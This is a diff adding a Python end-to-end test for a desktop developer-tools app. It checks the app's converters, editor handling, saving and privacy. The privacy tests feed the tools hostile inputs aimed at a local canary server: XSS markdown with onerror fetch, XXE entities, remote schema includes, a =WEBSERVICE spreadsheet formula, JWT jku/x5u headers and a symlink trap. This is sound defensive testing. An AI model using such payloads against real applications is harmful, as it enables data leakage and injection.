@@ -1,0 +1,332 @@
+"""Раздел "Инструменты": каждый на примере, работа в редакторе, очистка, сохранение и приватность.
+Данные только выдуманные. Сторожевой адрес слышит любое обращение, даже без самих данных."""
+import http.server, json, os, pathlib, subprocess, threading, time
+
+MARK = "MARKER-7f3a91"
+# Что должно быть в результате примера.
+EXPECT = {
+    "json": '"id": 90071992547409931', "sql": "LEFT JOIN customers", "xml": "<customer>Анна</customer>", "time": "2026-12-23T", "cron": "по будням", "table": "Чай, зеленый",
+    "yaml": "total: 4310.50", "number": "3735928559", "diff": "store: redis", "lists": "vera@example.com", "text": "Символов", "escape": "C:\\\\temp\\nСказал", "markdown": "Выпуск 2.4",
+    "base64": "0J/RgNC40LLQtdGCLCDQvNC40YA=", "b64image": "data:image/png;base64,iVBOR", "jwt": "Подпись верна", "url": "чай", "html": "&lt;a href=", "gzip": "H4sI", "qr": "байт",
+    "cert": "shop.example.com, www.example.com", "hash": "5d41402abc4b2a76b9719d911017c592", "password": "Стойкость", "uuid": "-4", "lorem": ".", "jsonpath": "Чай зеленый", "regex": "2026-12-23",
+    "xsd": "это не число", "image": "байт", "vision": "Протанопия"}
+# Плохой ввод и слова ошибки.
+WRONG = {
+    "json": ('{"a": 1,}', "Лишняя запятая"), "sql": ("select 'x", "Кавычка не закрыта"), "xml": ("<a><b></a>", "Закрывающий тег"), "time": ("вчера", "Дату не понять"), "cron": ("* * *", "5 полей"),
+    "table": ('{"a": 1}', "Нужен массив"), "yaml": ("{", "JSON обрывается"), "number": ("12x", "Это не целое число"), "escape": None, "base64": None, "jwt": ("abc", "Токен не разобрать"),
+    "url": ("http://[::1", "Адрес не разобрать"), "cert": ("-----BEGIN CERTIFICATE-----\nAAAA\n-----END CERTIFICATE-----", "Сертификат поврежден"), "jsonpath": ("[1", "JSON обрывается"), "xsd": ("<a", "XML")}
+
+
+class Canary(http.server.BaseHTTPRequestHandler):
+    hits = []
+
+    def do_GET(self):
+        Canary.hits.append(self.path)
+        self.send_response(200)
+        self.end_headers()
+
+    do_POST = do_HEAD = do_GET
+
+    def log_message(self, *_):
+        pass
+
+
+def run(c, home):
+    js, ok, wait, click = c.js, c.ok, c.wait, c.click
+    out = "text('#t-out')"
+
+    def put(selector, text):
+        js(f"($('{selector}').value = {json.dumps(text)}, $('{selector}').dispatchEvent(new Event('input', {{bubbles: true}})), 1)")
+
+    def go(tool):
+        js(f"window.tim.go('tools', {json.dumps(tool)})")
+
+    def knob(name, value):
+        js(f"(k => (k.value = {json.dumps(value)}, k.dispatchEvent(new Event('input', {{bubbles: true}})), 1))($('[data-knob={name}]'))")
+
+    def press(code, chars="", cmd=False, shift=False):
+        arg = f"{code}|{chars}|{'c' if cmd else ''}|{'s' if shift else ''}"
+        js(f"fetch('/api/do?' + new URLSearchParams([['what', 'press'], ['arg', {json.dumps(arg)}]]), {{method: 'POST'}}) && 1")
+        time.sleep(.12)
+
+    canary = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Canary)
+    threading.Thread(target=canary.serve_forever, daemon=True).start()
+    trap = f"http://127.0.0.1:{canary.server_port}"
+    js(f"fetch('{trap}/control', {{mode: 'no-cors'}}).catch(() => 0) && 1")
+    time.sleep(.3)
+    ok("сторожевой адрес слышит обращения", Canary.hits == ["/control"], str(Canary.hits))
+    js(f"(new Image().src = '{trap}/img', document.head.insertAdjacentHTML('beforeend', '<link rel=stylesheet href=\"{trap}/css\"><style>@font-face {{font-family: x; src: url({trap}/font)}} .probe {{font-family: x; background: url({trap}/bg)}}</style>'), document.body.insertAdjacentHTML('beforeend', '<i class=probe>x</i><iframe src=\"{trap}/frame\"></iframe>'), 1)")
+    time.sleep(.6)
+    ok("чужие картинки, стили, шрифты и рамки закрыты политикой страницы", Canary.hits == ["/control"], str(Canary.hits))
+    js("(document.querySelectorAll('.probe, iframe, link[href^=http]').forEach(x => x.remove()), 1)")
+
+    # Соединения самой программы: до инструментов и во время них.
+    seen, stop = set(), threading.Event()
+
+    def sockets():
+        text = subprocess.run(["lsof", "-nP", "-a", "-p", str(c.window.pid), "-i"], capture_output=True, text=True).stdout
+        return {line.split()[8] for line in text.splitlines()[1:]}
+
+    def watch():
+        while not stop.is_set():
+            seen.update(sockets())
+            stop.wait(.1)
+
+    threading.Thread(target=watch, daemon=True).start()
+
+    js("window.tim.go('now')")
+    c.key("Digit6", meta=True)
+    ok("каталог из тридцати инструментов", wait("document.querySelectorAll('[data-open]').length === 30 && document.querySelectorAll('.t-group').length === 7"), js("text('#t-list')"))
+    for tool, want in EXPECT.items():
+        go(tool)
+        click("[data-t=sample]") if js("!!$('[data-t=sample]')") else None
+        ok(f"{tool}: пример", wait(f"{out}.includes({json.dumps(want)})", 6), js(out)[:300])
+    for tool, bad in WRONG.items():
+        go(tool)
+        if bad is None:
+            knob("mode", "off")
+            bad = ("\\x", "Неизвестная последовательность") if tool == "escape" else ("при вет", "Такого символа")
+        put("#t-text", bad[0])
+        if tool in ("jsonpath", "xsd"):
+            put("#t-more", "$.a" if tool == "jsonpath" else "<a/>")
+        ok(f"{tool}: ошибка названа", wait(f"text('.fault').includes({json.dumps(bad[1])})", 4), js(out)[:300])
+
+    maze(c, js, ok, wait, click, put, go, knob, out)
+    editor(c, js, ok, wait, click, put, go, press, out)
+    files(c, home, js, ok, wait, click, put, go, out)
+    leaving(c, home, js, ok, wait, click, put, go, press, out)
+    privacy(c, home, js, ok, wait, click, put, go, knob, out, trap)
+
+    stop.set()
+    foreign = {s for s in seen if not all(p.startswith(("127.0.0.1", "[::1]", "*")) for p in s.replace("(LISTEN)", "").split("->"))}
+    ok("во время работы инструментов программа наружу не соединялась", not foreign, str(foreign))
+    canary.shutdown()
+    js("window.tim.go('now')")
+
+
+def maze(c, js, ok, wait, click, put, go, knob, out):
+    """Сквозные сценарии: ответ сервиса, токен, адрес."""
+    go(None)
+    put("#t-paste", '{"id": 17, "name": "Анна", "tags": ["a"]}')
+    ok("по вставке предложены инструменты, но ничего не открыто", js("text('#t-guess').startsWith('JSON') && !!$('#t-paste')") is True)
+    click("#t-guess [data-open=json]")
+    ok("вставка перешла в инструмент", wait(f"{out}.includes('\"id\": 17')"), js(out))
+    js("(s => (s.value = 'jsonpath', s.dispatchEvent(new Event('change', {bubbles: true})), 1))($('[data-next]'))")
+    put("#t-more", "$.name")
+    ok("ответ: из JSON в JSONPath", wait(f"{out}.includes('\"Анна\"') && !{out}.includes('17')"), js(out))
+    js("(s => (s.value = 'diff', s.dispatchEvent(new Event('change', {bubbles: true})), 1))($('[data-next]'))")
+    put("#t-more", '[\n  "Борис"\n]')
+    ok("ответ: результат сравнен с прежним", wait("[...document.querySelectorAll('.diff mark')].map(m => m.textContent).join() === 'Анна,Борис'"), js(out))
+    go("jwt")
+    click("[data-t=sample]")
+    wait(f"{out}.includes('Подпись верна')")
+    put("#t-more", "")
+    ok("токен: без ключа сказано, что подпись не проверена", wait(f"{out}.includes('Подпись не проверена') && {out}.includes('Действует до')"), js(out))
+    put("#t-more", "другой")
+    ok("токен: чужой ключ не сходится", wait(f"{out}.includes('не сходится')"), js(out))
+    go("url")
+    put("#t-text", "https://example.com/a%20b?q=%D1%87%D0%B0%D0%B9+1&x")
+    ok("адрес разобран без открытия", wait(f"{out}.includes('чай 1') && {out}.includes('/a b') && {out}.includes('(без значения)')"), js(out))
+    for tool, text in (("base64", "Привет 👍"), ("yaml", '{"a": "012", "b": 1.10}'), ("escape", 'a"b\\'), ("html", "<b>&</b>"), ("gzip", "сжать 👍")):
+        go(tool)
+        put("#t-text", text)
+        wait("!!$('.res')")
+        there = js("text('.res')")
+        click("[data-t=swap]")
+        same = "JSON.stringify(JSON.parse(text('.res')))" if tool == "yaml" else "text('.res')"
+        want = json.dumps(json.loads(text), separators=(",", ":"), ensure_ascii=False) if tool == "yaml" else text
+        ok(f"{tool}: туда и обратно", wait(f"$('.res') && $('#t-text').value === {json.dumps(there)} && {same} === {json.dumps(want)}"), js(out))
+
+
+def editor(c, js, ok, wait, click, put, go, press, out):
+    go("text")
+    js("$('#t-text').focus()")
+    for ch, code in (("a", 0), ("b", 11), ("c", 8)):
+        press(code, ch)
+    ok("настоящий ввод доходит до поля", wait("$('#t-text').value === 'abc'", 3), js("$('#t-text').value"))
+    press(123, "\uf702")
+    press(36, "\r")
+    press(49, " ")
+    ok("стрелки, Enter и пробел работают как в редакторе", wait("$('#t-text').value === 'ab\\n c'", 3), js("JSON.stringify([$('#t-text').value, $('#t-text').selectionStart])"))
+    press(126, "\uf700")
+    ok("стрелка вверх двигает курсор, а не список", js("$('#t-text').selectionStart < 3 && document.activeElement.id === 't-text'") is True)
+    js("($('#t-text').setSelectionRange(1, 3), 1)")
+    was = js("window.keep = $('#t-text')") and 1
+    for _ in range(4):
+        js("(window.tim.pull(), 1)")
+        time.sleep(.15)
+    time.sleep(5.5)
+    ok("обновления окна не трогают поле и выделение", js("window.keep === $('#t-text') && window.keep.isConnected && window.keep.selectionStart === 1 && window.keep.selectionEnd === 3 && document.activeElement === window.keep") is True, str(was))
+    press(-1)
+    ok("отмена ввода жива после обновлений", wait("$('#t-text').value !== 'ab\\n c'", 3), js("$('#t-text').value"))
+    go("json")
+    put("#t-text", "[1]")
+    wait("!!$('[data-t=copy]')")
+    js("$('#t-text').focus()")
+    press(48, "\t")
+    ok("Tab уходит к следующему элементу", js("document.activeElement.id !== 't-text' && !!document.activeElement.closest('.tools')") is True, js("document.activeElement.outerHTML.slice(0, 200)"))
+    go("text")
+    put("#t-text", "данные")
+    js("$('#t-text').focus()")
+    press(53, "\x1b")
+    press(53, "\x1b")
+    ok("Esc не закрывает инструмент с данными", js("!!$('#t-text') && $('#t-text').value.length > 0 && document.activeElement !== $('#t-text')") is True)
+    js("$('#t-text').focus()")
+    press(40, "k", cmd=True)
+    ok("Cmd+K открывает поиск, данные остаются", wait("!!$('#query') && $('#query').value === '' && $('#t-text').value.length > 0", 3))
+    c.key("Escape")
+    click("[data-t=sample]")
+    ok("пример поверх данных спрашивает", wait("text('.ask').includes('Заменить данные примером')"))
+    c.key("Escape")
+    ok("отказ ничего не меняет", js("!$('#t-text').value.includes('Номер')") is True)
+    go("json")
+    click("[data-t=sample]")
+    wait("!!$('#t-in')")
+    js("$('#t-text').focus()")
+    press(3, "f", cmd=True)
+    ok("Cmd+F ищет в результате", js("document.activeElement.id === 't-in'") is True)
+    put("#t-in", "sku")
+    ok("найденное посчитано", js("text('#t-hits')") == "1 из 2", js("text('#t-hits')"))
+    put("#t-text", '{\n  "a": 1\n  "b": 2\n}')
+    wait("!!$('.fault button')")
+    click(".fault button")
+    ok("нажатие на ошибку ставит курсор на место", js("[document.activeElement.id, $('#t-text').selectionStart].join()") == "t-text,13", js("[document.activeElement.id, $('#t-text').selectionStart].join()"))
+
+    for query, first, note in (("jwt", "JWT", "инструмент по имени"), ("пароль", "Пароли", "инструмент по псевдониму"), ("сравн", "Сравнить тексты", "инструмент по началу слова")):
+        c.ask(query)
+        ok(f"Cmd+K: {note}", wait(f"text('.hits .row').startsWith({json.dumps(first)})"), js("text('.hits')"))
+    c.ask("cert")
+    ok("Cmd+K: имя команды остается за командой", js("text('.hits .head').startsWith('Разобрать') && text('.hits').includes('Сертификат')") is True, js("text('.hits')"))
+    c.ask("jwt")
+    c.key("Enter")
+    ok("Cmd+K открывает инструмент", wait("text('h1') === 'JWT' && !$('#over').childElementCount"))
+    c.key("BracketLeft", meta=True)
+    ok("Назад возвращает в поиск", wait("$('#query')?.value === 'jwt'"))
+    c.key("Escape")
+    for n, section in enumerate(("now", "ports", "sites", "servers", "disk", "tools"), 1):
+        c.key(f"Digit{n}", meta=True)
+        ok(f"Cmd+{n} - {section}", js("$('nav .on').dataset.go") == section)
+
+
+def files(c, home, js, ok, wait, click, put, go, out):
+    """Файл: выбор, сохранение новой копией. Место выбирает подставное окно из файла save-to."""
+    place = home / "Saved"
+    place.mkdir()
+    go("hash")
+    js("(d => (d.items.add(new File([new Uint8Array([0, 255, 1])], 'x.bin')), $('#t-file').files = d.files, $('#t-file').dispatchEvent(new Event('change', {bubbles: true})), 1))(new DataTransfer())")
+    ok("хеш файла по байтам", wait(f"text('.t-file').includes('x.bin') && {out}.includes('SHA512')"), js(out))
+    go("json")
+    put("#t-text", '{"a":1}')
+    wait("!!$('[data-t=save]')")
+    click("[data-t=save]")
+    time.sleep(.4)
+    ok("отмена сохранения ничего не создает", not list(place.iterdir()))
+    (home / "save-to").write_text(str(place))
+    (place / "data.json").write_text("прежнее")
+    (place / "victim").write_text("чужое")
+    (place / "data 2.json").symlink_to(place / "victim")
+    click("[data-t=save]")
+    ok("занятое имя и ссылка целы, файл сохранен рядом", wait("text('#toast') === 'Сохранено: data 3.json'") and (place / "data.json").read_text() == "прежнее" and (place / "victim").read_text() == "чужое"
+       and (place / "data 3.json").read_text() == '{\n  "a": 1\n}', js("text('#toast')"))
+    (home / "save-to").write_text(str(home / "nowhere"))
+    click("[data-t=save]")
+    ok("сбой сохранения назван", wait("text('#toast').startsWith('Не сохранено') || text('#toast').startsWith('не сохранено')"), js("text('#toast')"))
+    ok("буфер без команды не тронут", not (home / "clipboard").exists())
+    click("[data-t=copy]")
+    ok("копирование по кнопке", wait("text('#toast') === 'Скопировано'") and (home / "clipboard").read_text() == '{\n  "a": 1\n}')
+    (home / "clipboard").unlink()
+
+
+def leaving(c, home, js, ok, wait, click, put, go, press, out):
+    """После ухода, очистки и закрытия окна данных нет, запоздалый ответ их не возвращает."""
+    empty = f"!document.body.innerHTML.includes('{MARK}') && ![...document.querySelectorAll('textarea, input')].some(x => x.value.includes('{MARK}'))"
+
+    def fill():
+        go("base64")
+        js("$('#t-text').focus()")
+        put("#t-text", MARK)
+        wait("!!$('.res')")
+
+    fill()
+    press(0, "a")
+    click("[data-t=wipe]")
+    ok("Очистить стирает ввод и результат", js(f"{empty} && $('#t-text').value === '' && !$('.res')") is True)
+    press(-1)
+    time.sleep(.2)
+    ok("отмена после очистки ничего не возвращает", js(empty) is True)
+    fill()
+    js("window.tim.go('ports')")
+    c.key("BracketLeft", meta=True)
+    js("window.tim.go('tools', 'base64')")
+    ok("после ухода в другой раздел поле пустое", js(empty) is True)
+    fill()
+    go("url")
+    js("window.tim.go('tools', 'base64')")
+    ok("после другого инструмента поле пустое", js(empty) is True)
+    go("regex")
+    put("#t-more", "(a+)+$")
+    put("#t-text", "a" * 60 + "! " + MARK)
+    ok("долгую операцию видно", wait("text('#t-state').includes('Считаю')", 3))
+    c.tool("window_control", action="close")
+    ok("закрытие окна стирает поля сразу", wait(empty, 2))
+    put("#t-text", "новое")
+    time.sleep(3)
+    ok("запоздалый ответ не вернул данных", js(f"{empty} && $('#t-text').value === 'новое'") is True, js(out))
+    go("image")
+    click("[data-t=sample]")
+    wait("document.querySelectorAll('.both img').length === 2")
+    urls = js("(window.old = [...document.querySelectorAll('.both img')].map(x => x.src), window.freed = [], window.realFree = URL.revokeObjectURL, URL.revokeObjectURL = (u) => (freed.push(u), realFree.call(URL, u)), window.old.length)")
+    c.tool("window_control", action="close")
+    time.sleep(.3)
+    gone = js("(URL.revokeObjectURL = realFree, old.every(u => freed.includes(u)))")
+    ok("превью картинок освобождены", urls == 2 and gone is True)
+
+
+def privacy(c, home, js, ok, wait, click, put, go, knob, out, trap):
+    before, runs = len(Canary.hits), c.view("JSON.stringify(v.runs ?? [])")
+    evil = f'''# {MARK}
+![pic]({trap}/md.png) [link]({trap}/link) <{trap}/auto>
+<img src="{trap}/raw.png" onerror="fetch('{trap}/js')"><script>fetch('{trap}/script')</script>
+<button data-run="cert example.invalid" data-act="quit" data-args="[]" id="evil">x</button>
+<a data-go="ports" href="{trap}/a">y</a><style>@import "{trap}/style";</style>'''
+    go("markdown")
+    put("#t-text", evil)
+    wait(f"text('.page').includes('{MARK}')")
+    ok("превью без атрибутов, ссылок и картинок", js("[...document.querySelectorAll('.page *')].every(x => !x.attributes.length) && !$('.page img, .page a, .page script, .page button, .page style')") is True, js("$('.page')?.innerHTML"))
+    js("([...document.querySelectorAll('.page, .page *')].forEach(x => x.click()), 1)")
+    ok("нажатия внутри превью ничего не запускают", js("text('h1') === 'Markdown' && !$('#over').childElementCount") is True and c.view("JSON.stringify(v.runs ?? [])") == runs)
+    ok("адрес ссылки виден текстом", js(f"text('.page').includes('{trap}/link')") is True)
+    knob("show", "html")
+    time.sleep(.4)
+    for tool, text, more in (
+        ("xml", f'<!DOCTYPE a [<!ENTITY x SYSTEM "{trap}/dtd">]><?xml-stylesheet href="{trap}/xsl"?><a>{MARK}</a>', ""), ("xml", f'<!DOCTYPE a SYSTEM "{trap}/ext.dtd" [<!ENTITY x SYSTEM "{trap}/ent">]><a>&x;{MARK}</a>', ""),
+        ("xsd", f'<a xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:noNamespaceSchemaLocation="{trap}/hint.xsd">{MARK}</a>', f'<xs:schema xmlns:xs="http://www.w3.org/2001/XMLSchema"><xs:include schemaLocation="{trap}/inc.xsd"/><xs:import namespace="u" schemaLocation="{trap}/imp.xsd"/><xs:element name="a"/></xs:schema>'),
+        ("yaml", f'{{"$ref": "{trap}/ref", "m": "{MARK}"}}', ""), ("json", f'{{"$schema": "{trap}/schema", "m": "{MARK}"}}', ""), ("url", f"{trap}/open?m={MARK}", ""), ("html", f'<img src="{trap}/h.png">{MARK}', ""),
+        ("table", f'[{{"a": "=WEBSERVICE(\\"{trap}/x\\")", "m": "{MARK}"}}]', ""), ("diff", f"<img src={trap}/d>{MARK}", "b"), ("lists", MARK, MARK), ("text", MARK, ""), ("escape", MARK, ""), ("base64", MARK, ""), ("gzip", MARK, ""),
+        ("qr", f"{trap}/qr?{MARK}", ""), ("hash", MARK, ""), ("sql", f"select '{MARK}'", ""), ("regex", MARK, "M+"), ("jsonpath", f'["{MARK}"]', "$[0]"), ("cert", MARK, ""), ("time", MARK, ""), ("cron", MARK, ""), ("number", MARK, ""),
+        # Заголовок {"alg":"RS256","jku":".../jwks"}: ключ по ссылке из токена не берется.
+        ("jwt", c.token({"alg": "RS256", "jku": f"{trap}/jwks", "x5u": f"{trap}/x5u"}, {"m": MARK}), "-----BEGIN PUBLIC KEY-----")):
+        go(tool)
+        if more:
+            put("#t-more", more)
+        put("#t-text", text)
+        ok(f"{tool}: ответ есть и чужих узлов нет", wait(f"$('#t-out').childElementCount > 0 && !text('#t-state').includes('Считаю') && !$('#t-out img[src^=http], #t-out a, #t-out script')", 4), js("$('#t-out').innerHTML.slice(0, 300)"))
+        time.sleep(.25)
+    svg = f'<svg xmlns="http://www.w3.org/2000/svg"><image href="{trap}/svg"/></svg>'
+    go("image")
+    js(f"(d => (d.items.add(new File([{json.dumps(svg)}], 'a.png', {{type: 'image/png'}})), $('#t-file').files = d.files, $('#t-file').dispatchEvent(new Event('change', {{bubbles: true}})), 1))(new DataTransfer())")
+    ok("SVG под видом картинки не принят", wait("text('.fault').includes('не картинка')"), js(out))
+    time.sleep(.5)
+    ok("ни одного обращения по адресам из данных", len(Canary.hits) == before, str(Canary.hits[before:]))
+    ok("в адресах запросов данных нет", js(f"!performance.getEntriesByType('resource').some(e => decodeURIComponent(e.name).includes('{MARK}')) && !location.href.includes('{MARK}') && !JSON.stringify(history.state).includes('{MARK}')") is True)
+    # Единственная запись - счетчик самого Wails.
+    ok("в хранилищах страницы данных нет", c.tool("js_eval", js="return localStorage.length + Object.keys(sessionStorage).filter(k => !k.startsWith('__wails')).length + (await indexedDB.databases()).length + document.cookie.length") == 0
+       and js(f"!JSON.stringify(sessionStorage).includes('{MARK}')") is True)
+    ok("данные не ушли в общее состояние окна", c.view(f"!JSON.stringify(v).includes('{MARK}')") is True and c.view("JSON.stringify(v.runs ?? [])") == runs)
+    js("window.tim.go('now')")
+    js("window.tim.find()")
+    ok("поиск данных не помнит", js(f"!document.body.innerHTML.includes('{MARK}')") is True)
+    c.key("Escape")
+    places = [home, c.HERE / "build/check.log"] + [pathlib.Path.home() / "Library" / d / n for d in ("WebKit", "Caches", "Saved Application State", "HTTPStorages", "Preferences") for n in ("tim-desktop-check", "dev.tim.desktop.check")]
+    found = [str(f) for p in places if p.exists() for f in ([p] if p.is_file() else p.rglob("*")) if f.is_file() and not f.is_symlink() and os.access(f, os.R_OK) and MARK.encode() in f.read_bytes()]
+    ok("в файлах, журнале и кэше WebKit данных нет", not found, str(found))
